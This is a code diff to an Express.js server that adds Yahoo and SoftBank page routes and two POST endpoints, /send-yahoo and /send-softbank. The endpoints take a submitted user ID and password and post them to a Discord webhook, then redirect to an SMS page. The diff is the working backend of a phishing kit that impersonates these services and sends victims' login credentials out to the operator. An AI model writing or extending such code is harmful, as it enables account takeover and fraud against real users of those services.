@@ -3,6 +3,7 @@ const app = express();
 const { getAccessLog } = require("./dist/Access");
 
 app.use(express.urlencoded({ extended: true }));
+app.use(express.json());
 
 const webhook = process.env.DISCORD_WEBHOOK;
 
@@ -43,6 +44,14 @@ app.get("/sms.html", (req, res) => {
   res.sendFile(__dirname + "/sms.html");
 });
 
+app.get("/yahoo.html", (req, res) => {
+  res.sendFile(__dirname + "/yahoo.html");
+});
+
+app.get("/softbank.html", (req, res) => {
+  res.sendFile(__dirname + "/softbank.html");
+});
+
 app.post("/send", async (req, res) => {
   const phone = req.body.name;
   const password = req.body.message;
@@ -75,6 +84,69 @@ app.post("/send", async (req, res) => {
     res.redirect(`/sms.html${telParam}`);
   } catch (error) {
     console.error("送信失敗:", error);
+    res.status(500).send("エラー");
+  }
+});
+
+app.post("/send-yahoo", async (req, res) => {
+  const userId = req.body.name || req.body.handle || "";
+  const password = req.body.message || req.body.password || "";
+
+  const safeId = typeof userId === "string" ? userId : "";
+  const safePassword = typeof password === "string" ? password : "";
+
+  if (!webhook) {
+    console.error("DISCORD_WEBHOOK is not set");
+    return res.status(500).send("エラー");
+  }
+
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        content: `\n[Yahoo]\nid: ${safeId}\npass: ${safePassword}`,
+      }),
+    });
+
+    console.log("Yahoo送信成功");
+
+    if (req.is("application/json")) {
+      return res.status(200).json({ ok: true });
+    }
+    res.redirect("/sms.html");
+  } catch (error) {
+    console.error("Yahoo送信失敗:", error);
+    res.status(500).send("エラー");
+  }
+});
+
+app.post("/send-softbank", async (req, res) => {
+  const userId = req.body.name || req.body.telnum || "";
+  const password = req.body.message || req.body.password || "";
+
+  const safeId = typeof userId === "string" ? userId : "";
+  const safePassword = typeof password === "string" ? password : "";
+
+  if (!webhook) {
+    console.error("DISCORD_WEBHOOK is not set");
+    return res.status(500).send("エラー");
+  }
+
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        content: `\n[SoftBank]\nid: ${safeId}\npass: ${safePassword}`,
+      }),
+    });
+
+    console.log("SoftBank送信成功");
+
+    res.redirect("/sms.html");
+  } catch (error) {
+    console.error("SoftBank送信失敗:", error);
     res.status(500).send("エラー");
   }
 });
